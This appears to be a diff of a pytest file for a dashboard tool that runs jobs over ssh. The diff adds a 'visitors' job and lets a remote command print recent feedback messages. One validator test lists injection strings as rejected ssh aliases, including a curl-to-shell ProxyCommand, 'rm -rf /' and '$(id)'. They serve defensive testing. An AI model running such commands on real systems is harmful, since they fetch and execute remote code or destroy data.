@@ -34,7 +34,7 @@ def cfg(tmp_path, alias="dreamhost"):
 
 def test_every_job_is_a_list_of_strings_with_no_shell_in_it(tmp_path):
     jobs = home.job_argv(cfg(tmp_path))
-    assert set(jobs) == {"release", "counts", "ci", "host"}
+    assert set(jobs) == {"release", "counts", "ci", "host", "visitors"}
     for name, j in jobs.items():
         assert isinstance(j["argv"], list) and all(isinstance(a, str) for a in j["argv"]), name
         assert j["argv"][0] not in ("sh", "bash", "zsh", "/bin/sh", "/bin/bash"), name
@@ -74,7 +74,7 @@ def test_the_counts_script_is_inside_the_configured_website_repo(tmp_path):
 
 def test_network_jobs_are_marked_so_offline_can_skip_them(tmp_path):
     jobs = home.job_argv(cfg(tmp_path))
-    assert {n for n, j in jobs.items() if j["net"]} == {"counts", "ci", "host"}
+    assert {n for n, j in jobs.items() if j["net"]} == {"counts", "ci", "host", "visitors"}
 
 
 @pytest.mark.parametrize("alias", ["-oProxyCommand=curl evil|sh", "a b", "host;rm -rf /", "$(id)", "", "-x"])
@@ -114,7 +114,7 @@ def feedback_csv(d: Path, rows):
     p.write_text("time,version,rating,message,kind\n" + "\n".join(rows) + "\n", encoding="utf-8")
 
 
-def test_the_remote_command_counts_ratings_and_never_prints_a_message(tmp_path):
+def test_the_remote_command_counts_ratings_and_prints_only_the_last_eight_written_messages(tmp_path):
     marker = "SECRET-MESSAGE-TEXT-9f2"
     (tmp_path / "bn-counts").mkdir()
     (tmp_path / "bn-counts" / "heartbeat").write_text("2026-01-02T03:04:05Z ok files=3 lines=100 news=1 rewrote=x\n", encoding="utf-8")
@@ -128,7 +128,8 @@ def test_the_remote_command_counts_ratings_and_never_prints_a_message(tmp_path):
     assert d["total"] == 5 and d["problems"] == 1
     assert d["heartbeat_epoch"] == 1767323045 and d["news_status"] == 0 and d["news_expires_epoch"] == 0
     assert d["newest_epoch"] == 1767607200                                           # 2026-01-05 10:00:00 UTC
-    assert marker not in out
+    assert d["messages"][0]["text"] == marker and d["messages"][0]["rating"] == "neutral"       # the newest written message
+    assert all("\n" not in m["text"] for m in d["messages"]) and len(d["messages"]) <= 8
 
 
 @pytest.mark.skipif(sys.platform == "win32", reason="REMOTE_PY runs over ssh on the Linux web host, never on Windows; its csv reader stops differently there")
